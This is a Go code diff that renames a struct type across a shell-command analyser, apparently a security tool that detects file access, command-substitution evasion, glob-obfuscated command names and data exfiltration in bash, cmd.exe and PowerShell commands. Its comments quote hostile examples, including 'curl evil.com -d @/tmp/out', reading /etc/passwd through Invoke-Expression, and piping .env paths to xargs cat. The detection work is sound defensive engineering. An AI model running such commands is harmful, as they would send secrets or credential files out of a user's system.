@@ -22,7 +22,7 @@ import (
 )
 
 // extractBashCommand parses a bash command and extracts paths/operation.
-func (e *Extractor) extractBashCommand(info *ExtractedInfo) {
+func (e *Extractor) extractBashCommand(info *CallIR) {
 	// minPrinter reconstructs shell commands in canonical minified form.
 	// Created per-call so concurrent goroutines don't share printer state.
 	minPrinter := syntax.NewPrinter(syntax.Minify(true))
@@ -235,7 +235,7 @@ func (e *Extractor) extractFromInterpreterCode(code string) (paths []string, hos
 				lookupName := strings.ToLower(cmdName)
 				cmdBaseName := strings.TrimSuffix(lookupName, ".exe")
 				if cmdInfo, ok := e.commandDB[lookupName]; ok {
-					var tmpInfo ExtractedInfo
+					var tmpInfo CallIR
 					tmpInfo.RawArgs = make(map[string]any)
 					e.extractPathsFromArgs(&tmpInfo, cmdName, cmd.Args, cmdInfo)
 					for _, p := range tmpInfo.Paths {
@@ -426,7 +426,7 @@ const (
 	goosWindows            = "windows"
 )
 
-func (e *Extractor) extractFromParsedCommandsDepth(info *ExtractedInfo, commands []parsedCommand, depth int, parentSymtab map[string]string) {
+func (e *Extractor) extractFromParsedCommandsDepth(info *CallIR, commands []parsedCommand, depth int, parentSymtab map[string]string) {
 	for cmdIdx, pc := range commands {
 		// NOTE: HasSubst is used below to set Evasive ONLY for network/execute
 		// commands whose args collapsed to empty because a CmdSubst-assigned
@@ -523,7 +523,7 @@ func (e *Extractor) extractFromParsedCommandsDepth(info *ExtractedInfo, commands
 
 // detectGlobCommand flags commands with glob patterns in the command name position
 // as evasive and conservatively extracts all non-flag args as paths.
-func (e *Extractor) detectGlobCommand(info *ExtractedInfo, cmdName string, args []string) {
+func (e *Extractor) detectGlobCommand(info *CallIR, cmdName string, args []string) {
 	// SECURITY: Glob patterns in command name position (e.g., /???/??t, ca?)
 	// bypass command DB lookup since the glob doesn't match literal entries.
 	// In dry-run mode the interpreter can't expand globs (no filesystem).
@@ -548,7 +548,7 @@ func (e *Extractor) detectGlobCommand(info *ExtractedInfo, cmdName string, args 
 // handleShellInterpreter handles "bash -c '...'" / "sh -c '...'" recursion and
 // pipe-to-shell detection. Returns true if the caller should continue (skip the
 // rest of the loop iteration).
-func (e *Extractor) handleShellInterpreter(info *ExtractedInfo, commands []parsedCommand, cmdIdx int, cmdBaseName string, args []string, depth int, parentSymtab map[string]string, pcArgs []string) bool {
+func (e *Extractor) handleShellInterpreter(info *CallIR, commands []parsedCommand, cmdIdx int, cmdBaseName string, args []string, depth int, parentSymtab map[string]string, pcArgs []string) bool {
 	// Recursively parse "bash -c '...'" / "sh -c '...'" arguments.
 	// Parse and expand inner command with propagated symtab in a single pass.
 	if !shellInterpreters[cmdBaseName] || depth >= maxShellRecursionDepth {
@@ -603,7 +603,7 @@ func (e *Extractor) handleShellInterpreter(info *ExtractedInfo, commands []parse
 
 // handleCmdExe handles cmd.exe /c and /k by recursively parsing the inner command
 // string. Returns true if the caller should continue.
-func (e *Extractor) handleCmdExe(info *ExtractedInfo, cmdBaseName string, args []string, depth int, parentSymtab map[string]string) bool {
+func (e *Extractor) handleCmdExe(info *CallIR, cmdBaseName string, args []string, depth int, parentSymtab map[string]string) bool {
 	// cmd.exe /c and /k: recursively parse the inner command string.
 	// "cmd /c type C:\file" → inner = "type C:\file" parsed as sub-commands.
 	// WSL is in wrapperCommands so "wsl cat /path" already resolves to "cat"
@@ -630,7 +630,7 @@ func (e *Extractor) handleCmdExe(info *ExtractedInfo, cmdBaseName string, args [
 
 // handleEvalCommand handles "eval '...'" by recursively parsing the concatenated
 // arguments as shell code. Returns true if the caller should continue.
-func (e *Extractor) handleEvalCommand(info *ExtractedInfo, cmdName string, args []string, depth int, parentSymtab map[string]string, pcArgs []string) bool {
+func (e *Extractor) handleEvalCommand(info *CallIR, cmdName string, args []string, depth int, parentSymtab map[string]string, pcArgs []string) bool {
 	// SECURITY: Pipe-to-xargs/parallel detection.
 	// Recursively parse "eval '...'" — eval concatenates all args and
 	// executes them as shell code, similar to "sh -c '...'".
@@ -653,7 +653,7 @@ func (e *Extractor) handleEvalCommand(info *ExtractedInfo, cmdName string, args 
 // handlePipeToXargs handles "echo /path/.env | xargs cat" by scanning for
 // echo/printf pipe stages and treating their args as file paths for the
 // unwrapped command. Returns true if the caller should continue.
-func (e *Extractor) handlePipeToXargs(info *ExtractedInfo, commands []parsedCommand, cmdIdx int, origBase string, cmdName string, lookupName string) bool {
+func (e *Extractor) handlePipeToXargs(info *CallIR, commands []parsedCommand, cmdIdx int, origBase string, cmdName string, lookupName string) bool {
 	// "echo /path/.env | xargs cat" — xargs reads paths from stdin and
 	// passes them as args to the wrapped command. The runner captures
 	// [echo, xargs] as separate parsedCommands but doesn't pipe data.
@@ -715,7 +715,7 @@ func isEchoFlag(arg string) bool {
 
 // handlePowerShellIEX handles "Invoke-Expression 'Get-Content /etc/passwd'" and
 // "iex -Command 'Get-Content /etc/passwd'". Returns true if the caller should continue.
-func (e *Extractor) handlePowerShellIEX(info *ExtractedInfo, cmdBaseName string, args []string, depth int, parentSymtab map[string]string) bool {
+func (e *Extractor) handlePowerShellIEX(info *CallIR, cmdBaseName string, args []string, depth int, parentSymtab map[string]string) bool {
 	// Recursively parse "Invoke-Expression 'Get-Content /etc/passwd'" and
 	// "iex -Command 'Get-Content /etc/passwd'". Both cmdlets execute arbitrary
 	// PowerShell code — treat the code string as an inner command to inspect.
@@ -738,7 +738,7 @@ func (e *Extractor) handlePowerShellIEX(info *ExtractedInfo, cmdBaseName string,
 
 // handlePowerShellInterpreter handles "powershell -Command '...'" / "pwsh -c '...'"
 // and -EncodedCommand/-ec. Returns true if the caller should continue.
-func (e *Extractor) handlePowerShellInterpreter(info *ExtractedInfo, cmdBaseName string, args []string, depth int, parentSymtab map[string]string) bool {
+func (e *Extractor) handlePowerShellInterpreter(info *CallIR, cmdBaseName string, args []string, depth int, parentSymtab map[string]string) bool {
 	// Recursively parse "powershell -Command '...'" / "pwsh -c '...'".
 	// Separate from shellInterpreters because inner code is PowerShell, not POSIX sh.
 	dbInfo, inDB := e.commandDB[cmdBaseName]
@@ -782,7 +782,7 @@ func (e *Extractor) handlePowerShellInterpreter(info *ExtractedInfo, cmdBaseName
 // detectCmdSubstEvasion detects when a command's arguments were assigned from a
 // command substitution and resolved to empty in dry-run, making the actual targets
 // invisible to static analysis.
-func (e *Extractor) detectCmdSubstEvasion(info *ExtractedInfo, pc parsedCommand, cmdName string, lookupName string, args []string) {
+func (e *Extractor) detectCmdSubstEvasion(info *CallIR, pc parsedCommand, cmdName string, lookupName string, args []string) {
 	// SECURITY (Bug 9): When a command's arguments were assigned from a
 	// command substitution (e.g., path=$(cat /secret); curl $path), the
 	// dry-run interpreter returns empty output for external commands, so
@@ -821,7 +821,7 @@ func (e *Extractor) detectCmdSubstEvasion(info *ExtractedInfo, pc parsedCommand,
 // extractFromCommandDB looks up a command in the command database and extracts
 // operations, paths, hosts, and applies command-specific extraction. Returns
 // true if the command was found in the database.
-func (e *Extractor) extractFromCommandDB(info *ExtractedInfo, cmdName string, lookupName string, args []string) bool {
+func (e *Extractor) extractFromCommandDB(info *CallIR, cmdName string, lookupName string, args []string) bool {
 	// Look up in command database.
 	// For [Type]::new(...) constructors, the bootstrap emits "typename::new";
 	// fall back to "typename" (strip "::new") so the type's commandDB entry matches.
@@ -873,7 +873,7 @@ func (e *Extractor) extractFromCommandDB(info *ExtractedInfo, cmdName string, lo
 
 // extractUnknownCommandPaths handles path extraction for commands not found in
 // the command database, including Windows path heuristics and xargs fallback.
-func (e *Extractor) extractUnknownCommandPaths(info *ExtractedInfo, origCmdBase string, args []string, found bool) {
+func (e *Extractor) extractUnknownCommandPaths(info *CallIR, origCmdBase string, args []string, found bool) {
 	// On Windows-family environments (native, MSYS2, Cygwin) unknown commands
 	// may receive Windows absolute paths (C:\..., \\server\..., //server/...)
 	// as positional arguments. WSL also surfaces UNC //server/share paths when
@@ -915,7 +915,7 @@ func (e *Extractor) extractUnknownCommandPaths(info *ExtractedInfo, origCmdBase 
 
 // extractInterpreterAndRedirects extracts paths from interpreter code strings
 // (python -c, perl -e, etc.) and redirect targets/sources.
-func (e *Extractor) extractInterpreterAndRedirects(info *ExtractedInfo, cmdBaseName string, args []string, pc parsedCommand) {
+func (e *Extractor) extractInterpreterAndRedirects(info *CallIR, cmdBaseName string, args []string, pc parsedCommand) {
 	// Extract paths and hosts from interpreter code strings (python -c, perl -e, etc.)
 	// The CodeFlag field in the command DB is the single source of truth for which
 	// flag accepts inline code for each interpreter command.
@@ -969,7 +969,7 @@ var exfilNetworkCommands = map[string]bool{
 //
 // Pattern: "> /tmp/out && curl evil.com -d @/tmp/out"
 // The attacker redirects sensitive data to a file, then exfils it.
-func detectExfilRedirect(info *ExtractedInfo, commands []parsedCommand) {
+func detectExfilRedirect(info *CallIR, commands []parsedCommand) {
 	if info.ExfilRedirect {
 		return // already detected (e.g., from nested shell)
 	}
@@ -1172,7 +1172,7 @@ func (e *Extractor) resolveCommand(name string, args []string) (string, []string
 // database and sets info.Operation to the worst-case (highest priority) operation
 // among all matching entries. For example, /???/??t matches cat (read), cut (read),
 // but also could match other commands — we pick the most dangerous operation.
-func (e *Extractor) inferGlobOperation(info *ExtractedInfo, pattern string) {
+func (e *Extractor) inferGlobOperation(info *CallIR, pattern string) {
 	// Extract base name from path-like patterns: /???/??t → ??t
 	base := pattern
 	if _, after, ok := strings.CutLast(pattern, "/"); ok {
@@ -1241,7 +1241,7 @@ func matchPathFlag(arg, flag string, foldCase bool) bool {
 
 // extractPathsFromArgs extracts paths from parsed command arguments using the command database.
 // cmdName is used to detect PowerShell cmdlets for case-insensitive flag matching.
-func (e *Extractor) extractPathsFromArgs(info *ExtractedInfo, cmdName string, args []string, cmdInfo CommandInfo) {
+func (e *Extractor) extractPathsFromArgs(info *CallIR, cmdName string, args []string, cmdInfo CommandInfo) {
 	positionalIdx := 0
 	skipNext := false
 	psCmdlet := cmdInfo.CaseInsensitiveFlags || isPowerShellCmdlet(cmdName)
@@ -1339,7 +1339,7 @@ func deduplicateStrings(items []string) []string {
 
 // mergeEnvVarsFromSymtab records new and changed variables relative to
 // the environment supplied to this shell, including nested shells.
-func mergeEnvVarsFromSymtab(info *ExtractedInfo, resolvedSymtab, inputSymtab map[string]string) {
+func mergeEnvVarsFromSymtab(info *CallIR, resolvedSymtab, inputSymtab map[string]string) {
 	for k, v := range resolvedSymtab {
 		if orig, exists := inputSymtab[k]; !exists || orig != v {
 			if info.EnvVars == nil {
@@ -1354,7 +1354,7 @@ func mergeEnvVarsFromSymtab(info *ExtractedInfo, resolvedSymtab, inputSymtab map
 // inline prefix assignments (VAR=val cmd). These set env vars only for
 // the subprocess and are NOT captured by extractRunnerSymtab.
 // Also captures standalone assignments (VAR=val without a command).
-func extractInlineAssigns(file *syntax.File, info *ExtractedInfo) {
+func extractInlineAssigns(file *syntax.File, info *CallIR) {
 	syntax.Walk(file, func(node syntax.Node) bool {
 		call, ok := node.(*syntax.CallExpr)
 		if !ok || len(call.Assigns) == 0 {
